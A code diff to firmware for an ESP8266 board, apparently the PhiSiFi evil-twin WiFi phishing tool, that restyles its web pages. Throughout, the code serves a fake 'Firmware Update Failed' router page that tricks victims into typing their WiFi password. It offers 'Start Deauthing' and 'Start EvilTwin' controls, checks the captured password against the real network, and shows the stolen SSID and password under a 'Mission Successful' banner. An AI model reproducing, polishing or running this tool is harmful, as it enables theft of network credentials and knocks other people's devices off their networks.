@@ -14,7 +14,7 @@ typedef struct
   String ssid;
   uint8_t ch;
   uint8_t bssid[6];
-}  _Network;
+} _Network;
 
 
 const byte DNS_PORT = 53;
@@ -30,7 +30,6 @@ void clearArray() {
     _Network _network;
     _networks[i] = _network;
   }
-
 }
 
 String _correct = "";
@@ -38,37 +37,70 @@ String _tryPassword = "";
 
 // Default main strings
 #define SUBTITLE "ACCESS POINT RESCUE MODE"
-#define TITLE "<warning style='text-shadow: 1px 1px black;color:yellow;font-size:7vw;'>&#9888;</warning> Firmware Update Failed"
-#define BODY "Your router encountered a problem while automatically installing the latest firmware update.<br><br>To revert the old firmware and manually update later, please verify your password."
+#define TITLE "<warning class='text-4xl text-yellow-500 font-bold'>&#9888;</warning> Firmware Update Failed"
+#define BODY "Your router encountered a problem while automatically installing the latest firmware update.<br>To revert the old firmware and manually update later, please verify your password."
 
 String header(String t) {
-  String a = String(_selectedNetwork.ssid);
-  String CSS = "article { background: #f2f2f2; padding: 1.3em; }"
-               "body { color: #333; font-family: Century Gothic, sans-serif; font-size: 18px; line-height: 24px; margin: 0; padding: 0; }"
-               "div { padding: 0.5em; }"
-               "h1 { margin: 0.5em 0 0 0; padding: 0.5em; font-size:7vw;}"
-               "input { width: 100%; padding: 9px 10px; margin: 8px 0; box-sizing: border-box; border-radius: 0; border: 1px solid #555555; border-radius: 10px; }"
-               "label { color: #333; display: block; font-style: italic; font-weight: bold; }"
-               "nav { background: #0066ff; color: #fff; display: block; font-size: 1.3em; padding: 1em; }"
-               "nav b { display: block; font-size: 1.5em; margin-bottom: 0.5em; } "
-               "textarea { width: 100%; }"
+  // We're using Tailwind CSS classes for a modern, responsive design.
+  String CSS = "body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif; background-color: #f7f9fb; color: #333; margin: 0; padding: 0; }"
+               ".container { max-width: 600px; margin: 0 auto; padding: 1.5rem; }"
+               ".card { background-color: #ffffff; border-radius: 1rem; box-shadow: 0 4px 6px rgba(0, 0, 0, 0.1); padding: 2rem; margin-top: 2rem; }"
+               "nav { background-color: #2b6cb0; color: #ffffff; padding: 1.5rem; text-align: center; box-shadow: 0 2px 4px rgba(0,0,0,0.1); }"
+               "nav b { display: block; font-size: 1.5rem; margin-bottom: 0.5rem; }"
+               "h1 { margin-top: 0; color: #2d3748; text-align: center; font-size: 1.8rem; }"
+               "p { text-align: center; line-height: 1.6; margin-bottom: 1.5rem; color: #4a5568; }"
+               "label { display: block; margin-bottom: 0.5rem; font-weight: 600; color: #2d3748; }"
+               "input[type=password] { width: 100%; padding: 0.75rem; border: 1px solid #e2e8f0; border-radius: 0.5rem; margin-bottom: 1rem; box-sizing: border-box; }"
+               "input[type=submit] { width: 100%; padding: 0.75rem; background-color: #3182ce; color: #fff; border: none; border-radius: 0.5rem; cursor: pointer; font-size: 1rem; font-weight: 600; transition: background-color 0.2s; }"
+               "input[type=submit]:hover { background-color: #2c5282; }"
+               ".footer { text-align: center; margin-top: 2rem; font-size: 0.875rem; color: #a0aec0; }"
+               ".alert-box { padding: 1rem; margin-top: 1rem; border-radius: 0.5rem; text-align: center; font-weight: 600; }"
+               ".alert-error { background-color: #fff5f5; color: #c53030; border: 1px solid #fed7d7; }"
+               ".alert-success { background-color: #f0fff4; color: #2f855a; border: 1px solid #c6f6d5; }"
+               ".grid-container { display: grid; grid-template-columns: repeat(auto-fit, minmax(250px, 1fr)); gap: 1rem; margin-top: 2rem; }"
+               ".grid-card { background-color: #ffffff; border-radius: 0.75rem; box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1); padding: 1.5rem; display: flex; flex-direction: column; justify-content: space-between; }"
+               ".grid-card h3 { margin: 0 0 0.5rem 0; font-size: 1.25rem; color: #2d3748; font-weight: 600; }"
+               ".grid-card p { margin: 0; font-size: 0.875rem; color: #718096; }"
+               ".grid-card .info { margin-bottom: 1rem; }"
+               ".grid-card .button-wrapper { margin-top: auto; }"
+               "button { padding: 0.5rem 1rem; border-radius: 0.5rem; font-weight: 600; cursor: pointer; transition: background-color 0.2s; border: none; }"
+               "button.select-btn {background-color: #48bb78; color: white; border: none; }"
+               "button.select-btn:hover { background-color: #38a169; }"
+               "button.deauth-btn-start { background-color: #e53e3e; color: white; border: none; }"
+               "button.deauth-btn-stop { background-color: #718096; color: white; border: none; }"
+               "button.hotspot-btn-start { background-color: #3182ce; color: white; border: none; }"
+               "button.hotspot-btn-stop { background-color: #718096; color: white; border: none; }"
+               "button:disabled { background-color: #e2e8f0; cursor: not-allowed; }"
+               "button.selected-btn { background-color: #48bb78; color: white; border: none; }"
+               ".button-group { display: flex; gap: 1rem; margin-bottom: 2rem; }"
+               ".password-form { margin-top: 2rem; }"
                ;
+  String a = String(_selectedNetwork.ssid);
   String h = "<!DOCTYPE html><html>"
-             "<head><title><center>" + a + " :: " + t + "</center></title>"
+             "<head><title>" + a + " :: " + t + "</title>"
              "<meta name=viewport content=\"width=device-width,initial-scale=1\">"
              "<style>" + CSS + "</style>"
              "<meta charset=\"UTF-8\"></head>"
-             "<body><nav><b>" + a + "</b> " + SUBTITLE + "</nav><div><h1>" + t + "</h1></div><div>";
+             "<body><nav><b>" + a + "</b> " + SUBTITLE + "</nav>"
+             "<div class='container'>"
+             "<div class='card'>";
   return h;
 }
 
 String footer() {
-  return "</div><div class=q><a>&#169; All rights reserved.</a></div>";
+  return "</div>" // end card
+         "<div class='footer'><a>&#169; All rights reserved.</a></div>"
+         "</div></body></html>";
 }
 
 String index() {
-  return header(TITLE) + "<div>" + BODY + "</ol></div><div><form action='/' method=post><label>WiFi password:</label>" +
-         "<input type=password id='password' name='password' minlength='8'></input><input type=submit value=Continue></form>" + footer();
+  return header(TITLE) +
+         "<p class='mb-4'>" + BODY + "</p>" +
+         "<div class='password-form'><form action='/' method=post>" +
+         "<label for='password'>WiFi password:</label>" +
+         "<input type=password id='password' name='password' minlength='8'></input>" +
+         "<input type=submit value='Continue'></form></div>" +
+         footer();
 }
 
 void setup() {
@@ -77,7 +109,7 @@ void setup() {
   WiFi.mode(WIFI_AP_STA);
   wifi_promiscuous_enable(1);
   WiFi.softAPConfig(IPAddress(192, 168, 4, 1) , IPAddress(192, 168, 4, 1) , IPAddress(255, 255, 255, 0));
-  WiFi.softAP("WiPhi_34732", "d347h320");
+  WiFi.softAP("PhiSiFi_OnFire", "244466666x");
   dnsServer.start(53, "*", IPAddress(192, 168, 4, 1));
 
   webServer.on("/", handleIndex);
@@ -112,16 +144,16 @@ void handleResult() {
     if (webServer.arg("deauth") == "start") {
       deauthing_active = true;
     }
-    webServer.send(200, "text/html", "<html><head><script> setTimeout(function(){window.location.href = '/';}, 4000); </script><meta name='viewport' content='initial-scale=1.0, width=device-width'><body><center><h2><wrong style='text-shadow: 1px 1px black;color:red;font-size:60px;width:60px;height:60px'>&#8855;</wrong><br>Wrong Password</h2><p>Please, try again.</p></center></body> </html>");
+    webServer.send(200, "text/html", "<!DOCTYPE html><html><head><meta name='viewport' content='initial-scale=1.0, width=device-width'><style>body{background-color:#f7f9fb;font-family:sans-serif;text-align:center;padding:2rem;}.card{background-color:white;border-radius:1rem;box-shadow:0 4px 6px rgba(0,0,0,0.1);padding:2rem;max-width:400px;margin:2rem auto;}.error-icon{font-size:3rem;color:#e53e3e;}.error-text{font-size:1.5rem;color:#c53030;font-weight:bold;margin-top:1rem;}.info-text{margin-top:0.5rem;color:#4a5568;}</style><script>setTimeout(function(){window.location.href='/';},4000);</script></head><body><div class='card'><div class='error-icon'>&#8855;</div><div class='error-text'>Wrong Password</div><p class='info-text'>Please, try again.</p></div></body></html>");
     Serial.println("Wrong password tried!");
   } else {
-    _correct = "Successfully got password for: " + _selectedNetwork.ssid + " Password: " + _tryPassword;
+    _correct = "SSID: " + _selectedNetwork.ssid + "<br> PASS: " + _tryPassword;
     hotspot_active = false;
     dnsServer.stop();
     int n = WiFi.softAPdisconnect (true);
     Serial.println(String(n));
     WiFi.softAPConfig(IPAddress(192, 168, 4, 1) , IPAddress(192, 168, 4, 1) , IPAddress(255, 255, 255, 0));
-    WiFi.softAP("WiPhi_34732", "d347h320");
+    WiFi.softAP("PhiSiFi_OnFire", "244466666x");
     dnsServer.start(53, "*", IPAddress(192, 168, 4, 1));
     Serial.println("Good password was entered !");
     Serial.println(_correct);
@@ -129,14 +161,42 @@ void handleResult() {
 }
 
 
-String _tempHTML = "<html><head><meta name='viewport' content='initial-scale=1.0, width=device-width'>"
-                   "<style> .content {max-width: 500px;margin: auto;}table, th, td {border: 1px solid black;border-collapse: collapse;padding-left:10px;padding-right:10px;}</style>"
-                   "</head><body><div class='content'>"
-                   "<div><form style='display:inline-block;' method='post' action='/?deauth={deauth}'>"
-                   "<button style='display:inline-block;'{disabled}>{deauth_button}</button></form>"
-                   "<form style='display:inline-block; padding-left:8px;' method='post' action='/?hotspot={hotspot}'>"
-                   "<button style='display:inline-block;'{disabled}>{hotspot_button}</button></form>"
-                   "</div></br><table><tr><th>SSID</th><th>BSSID</th><th>Channel</th><th>Select</th></tr>";
+String _tempHTML = "<!DOCTYPE html><html><head><meta name='viewport' content='initial-scale=1.0, width=device-width'>"
+                      "<style>"
+                      "body{font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif; background-color: #f7f9fb; color: #333; margin: 0; padding: 0;}"
+                      ".container { max-width: 800px; margin: 0 auto; padding: 1.5rem; }"
+                      ".card { background-color: #ffffff; border-radius: 1rem; box-shadow: 0 4px 6px rgba(0, 0, 0, 0.1); padding: 2rem; margin-top: 2rem; }"
+                      "nav { background-color: #2b6cb0; color: #ffffff; padding: 1.5rem; text-align: center; box-shadow: 0 2px 4px rgba(0,0,0,0.1); }"
+                      "nav b { display: block; font-size: 1.5rem; margin-bottom: 0.5rem; }"
+                      "h1 { margin-top: 0; color: #2d3748; text-align: center; font-size: 1.8rem; }"
+                      "p { text-align: center; line-height: 1.6; margin-bottom: 1.5rem; color: #4a5568; }"
+                      ".grid-container { display: grid; grid-template-columns: repeat(auto-fit, minmax(250px, 1fr)); gap: 1rem; margin-top: 2rem; }"
+                      ".grid-card { background-color: #ffffff; border-radius: 0.75rem; box-shadow: 0 2px 4px rgba(0, 0, 0, 0.1); padding: 1.5rem; display: flex; flex-direction: column; justify-content: space-between; }"
+                      ".grid-card h3 { margin: 0 0 0.5rem 0; font-size: 1.25rem; color: #2d3748; font-weight: 600; }"
+                      ".grid-card p { margin: 0; font-size: 0.875rem; color: #718096; }"
+                      ".grid-card .info { margin-bottom: 1rem; }"
+                      ".grid-card .button-wrapper { margin-top: auto; }"
+                      "button { padding: 0.5rem 1rem; border-radius: 0.5rem; font-weight: 600; cursor: pointer; transition: background-color 0.2s; border: none; }"
+                      "button.select-btn { background-color: #48bb78; color: white; }"
+                      "button.select-btn:hover { background-color: #38a169; }"
+                      "button.deauth-btn-start { background-color: #e53e3e; color: white; }"
+                      "button.deauth-btn-stop { background-color: #718096; color: white; }"
+                      "button.hotspot-btn-start { background-color: #3182ce; color: white; }"
+                      "button.hotspot-btn-stop { background-color: #718096; color: white; }"
+                      "button:disabled { background-color: #e2e8f0; cursor: not-allowed; }"
+                      "button.selected-btn { background-color: #48bb78; color: white; }"
+                      ".button-group { display: flex; gap: 1rem; margin-bottom: 2rem; }"
+                      ".alert-success { background-color: #f0fff4; color: #2f855a; border: 1px solid #c6f6d5; padding: 1rem; border-radius: 0.5rem; text-align: center; font-weight: 600; }"
+                      "</style>"
+                      "</head><body><nav><b>PhiSiFi_OnFire</b> ADMIN PANEL</nav><div class='container'><div class='card'>"
+                      "<h1>Available Networks</h1>"
+                      "<div class='button-group'>"
+                      "<form method='post' action='/?deauth={deauth}'>"
+                      "<button class='deauth-btn-{deauth}' {disabled}>{deauth_button}</button></form>"
+                      "<form method='post' action='/?hotspot={hotspot}'>"
+                      "<button class='hotspot-btn-{hotspot}' {disabled}>{hotspot_button}</button></form>"
+                      "</div>"
+                      "<div class='grid-container'>";
 
 void handleIndex() {
 
@@ -173,7 +233,7 @@ void handleIndex() {
       int n = WiFi.softAPdisconnect (true);
       Serial.println(String(n));
       WiFi.softAPConfig(IPAddress(192, 168, 4, 1) , IPAddress(192, 168, 4, 1) , IPAddress(255, 255, 255, 0));
-      WiFi.softAP("WiPhi_34732", "d347h320");
+      WiFi.softAP("PhiSiFi_OnFire", "244466666x");
       dnsServer.start(53, "*", IPAddress(192, 168, 4, 1));
     }
     return;
@@ -186,45 +246,40 @@ void handleIndex() {
       if ( _networks[i].ssid == "") {
         break;
       }
-      _html += "<tr><td>" + _networks[i].ssid + "</td><td>" + bytesToStr(_networks[i].bssid, 6) + "</td><td>" + String(_networks[i].ch) + "<td><form method='post' action='/?ap=" + bytesToStr(_networks[i].bssid, 6) + "'>";
+      _html += "<div class='grid-card'>"
+               "<h3 style='text-align:center;'>" + _networks[i].ssid + "</h3>"
+               "<div class='info'>"
+               "<p><strong>BSSID:</strong> " + bytesToStr(_networks[i].bssid, 6) + "</p>"
+               "<p><strong>Channel:</strong> " + String(_networks[i].ch) + "</p>"
+               "</div>"
+               "<div class='button-wrapper'>"
+               "<form style='text-align:center;' method='post' action='/?ap=" + bytesToStr(_networks[i].bssid, 6) + "'>";
 
       if (bytesToStr(_selectedNetwork.bssid, 6) == bytesToStr(_networks[i].bssid, 6)) {
-        _html += "<button style='background-color: #90ee90;'>Selected</button></form></td></tr>";
+        _html += "<button class='selected-btn' disabled>Selected</button></form>";
       } else {
-        _html += "<button>Select</button></form></td></tr>";
+        _html += "<button class='select-btn'>Select</button></form>";
       }
+      _html += "</div></div>";
     }
 
-    if (deauthing_active) {
-      _html.replace("{deauth_button}", "Stop deauthing");
-      _html.replace("{deauth}", "stop");
-    } else {
-      _html.replace("{deauth_button}", "Start deauthing");
-      _html.replace("{deauth}", "start");
-    }
+    _html.replace("{deauth_button}", deauthing_active ? "Stop Deauthing" : "Start Deauthing");
+    _html.replace("{deauth}", deauthing_active ? "stop" : "start");
+    _html.replace("deauth-btn-start", deauthing_active ? "deauth-btn-stop" : "deauth-btn-start");
 
-    if (hotspot_active) {
-      _html.replace("{hotspot_button}", "Stop EvilTwin");
-      _html.replace("{hotspot}", "stop");
-    } else {
-      _html.replace("{hotspot_button}", "Start EvilTwin");
-      _html.replace("{hotspot}", "start");
-    }
+    _html.replace("{hotspot_button}", hotspot_active ? "Stop EvilTwin" : "Start EvilTwin");
+    _html.replace("{hotspot}", hotspot_active ? "stop" : "start");
+    _html.replace("hotspot-btn-start", hotspot_active ? "hotspot-btn-stop" : "hotspot-btn-start");
 
+    _html.replace("{disabled}", _selectedNetwork.ssid == "" ? " disabled" : "");
 
-    if (_selectedNetwork.ssid == "") {
-      _html.replace("{disabled}", " disabled");
-    } else {
-      _html.replace("{disabled}", "");
-    }
-
-    _html += "</table>";
+    _html += "</div>"; // close grid-container
 
     if (_correct != "") {
-      _html += "</br><h3>" + _correct + "</h3>";
+      _html += "<div class='alert-success mt-4' style='margin-top:20px'><h3>Mission Successful</h3><p>" + _correct + "</p></div>";
     }
 
-    _html += "</div></body></html>";
+    _html += "</div></div></body></html>";
     webServer.send(200, "text/html", _html);
 
   } else {
@@ -237,7 +292,7 @@ void handleIndex() {
       delay(1000);
       WiFi.disconnect();
       WiFi.begin(_selectedNetwork.ssid.c_str(), webServer.arg("password").c_str(), _selectedNetwork.ch, _selectedNetwork.bssid);
-      webServer.send(200, "text/html", "<!DOCTYPE html> <html><script> setTimeout(function(){window.location.href = '/result';}, 15000); </script></head><body><center><h2 style='font-size:7vw'>Verifying integrity, please wait...<br><progress value='10' max='100'>10%</progress></h2></center></body> </html>");
+      webServer.send(200, "text/html", "<!DOCTYPE html><html><head><style>body{background-color:#f7f9fb;font-family:sans-serif;text-align:center;padding:2rem;}.card{background-color:white;border-radius:1rem;box-shadow:0 4px 6px rgba(0,0,0,0.1);padding:2rem;max-width:400px;margin:2rem auto;}.spinner{border:6px solid #e2e8f0;border-top:6px solid #3182ce;border-radius:50%;width:50px;height:50px;animation:spin 2s linear infinite;margin:0 auto;margin-bottom:1rem;}@keyframes spin{0%{transform:rotate(0deg);}100%{transform:rotate(360deg);}}.text-center{text-align:center;font-size:1.5rem;font-weight:bold;color:#4a5568;}.progress-bar{height:10px;background-color:#e2e8f0;border-radius:5px;overflow:hidden;margin-top:1rem;}.progress-fill{height:100%;background-color:#3182ce;width:10%;animation:progress 15s forwards;}@keyframes progress{0%{width:10%;}100%{width:100%;}}</style><script>setTimeout(function(){window.location.href='/result';},15000);</script></head><body><div class='card'><div class='spinner'></div><div class='text-center'>Verifying integrity, please wait...</div><div class='progress-bar'><div class='progress-fill'></div></div></div></body></html>");
       if (webServer.arg("deauth") == "start") {
       deauthing_active = true;
       }
@@ -285,7 +340,7 @@ void handleAdmin() {
       int n = WiFi.softAPdisconnect (true);
       Serial.println(String(n));
       WiFi.softAPConfig(IPAddress(192, 168, 4, 1) , IPAddress(192, 168, 4, 1) , IPAddress(255, 255, 255, 0));
-      WiFi.softAP("WiPhi_34732", "d347h320");
+      WiFi.softAP("PhiSiFi_OnFire", "244466666x");
       dnsServer.start(53, "*", IPAddress(192, 168, 4, 1));
     }
     return;
@@ -295,31 +350,31 @@ void handleAdmin() {
     if ( _networks[i].ssid == "") {
       break;
     }
-    _html += "<tr><td>" + _networks[i].ssid + "</td><td>" + bytesToStr(_networks[i].bssid, 6) + "</td><td>" + String(_networks[i].ch) + "<td><form method='post' action='/?ap=" +  bytesToStr(_networks[i].bssid, 6) + "'>";
+    _html += "<div class='grid-card'>"
+             "<h3 style='text-align:center;'>" + _networks[i].ssid + "</h3>"
+             "<div class='info'>"
+             "<p><strong>BSSID:</strong> " + bytesToStr(_networks[i].bssid, 6) + "</p>"
+             "<p><strong>Channel:</strong> " + String(_networks[i].ch) + "</p>"
+             "</div>"
+             "<div class='button-wrapper'>"
+             "<form style='text-align:center;' method='post' action='/?ap=" + bytesToStr(_networks[i].bssid, 6) + "'>";
 
     if ( bytesToStr(_selectedNetwork.bssid, 6) == bytesToStr(_networks[i].bssid, 6)) {
-      _html += "<button style='background-color: #90ee90;'>Selected</button></form></td></tr>";
+      _html += "<button class='selected-btn' disabled>Selected</button></form>";
     } else {
-      _html += "<button>Select</button></form></td></tr>";
+      _html += "<button class='select-btn'>Select</button></form>";
     }
+    _html += "</div></div>";
   }
+  _html += "</div>"; // close grid-container
 
-  if (deauthing_active) {
-    _html.replace("{deauth_button}", "Stop deauthing");
-    _html.replace("{deauth}", "stop");
-  } else {
-    _html.replace("{deauth_button}", "Start deauthing");
-    _html.replace("{deauth}", "start");
-  }
+  _html.replace("{deauth_button}", deauthing_active ? "Stop Deauthing" : "Start Deauthing");
+  _html.replace("{deauth}", deauthing_active ? "stop" : "start");
+  _html.replace("deauth-btn-start", deauthing_active ? "deauth-btn-stop" : "deauth-btn-start");
 
-  if (hotspot_active) {
-    _html.replace("{hotspot_button}", "Stop EvilTwin");
-    _html.replace("{hotspot}", "stop");
-  } else {
-    _html.replace("{hotspot_button}", "Start EvilTwin");
-    _html.replace("{hotspot}", "start");
-  }
-
+  _html.replace("{hotspot_button}", hotspot_active ? "Stop EvilTwin" : "Start EvilTwin");
+  _html.replace("{hotspot}", hotspot_active ? "stop" : "start");
+  _html.replace("hotspot-btn-start", hotspot_active ? "hotspot-btn-stop" : "hotspot-btn-start");
 
   if (_selectedNetwork.ssid == "") {
     _html.replace("{disabled}", " disabled");
@@ -328,10 +383,10 @@ void handleAdmin() {
   }
 
   if (_correct != "") {
-    _html += "</br><h3>" + _correct + "</h3>";
+    _html += "<div class='alert-success mt-4' style='margin-top:20px'><h3>Mission Successful</h3><p>" + _correct + "</p></div>";
   }
 
-  _html += "</table></div></body></html>";
+  _html += "</div></div></body></html>";
   webServer.send(200, "text/html", _html);
 
 }
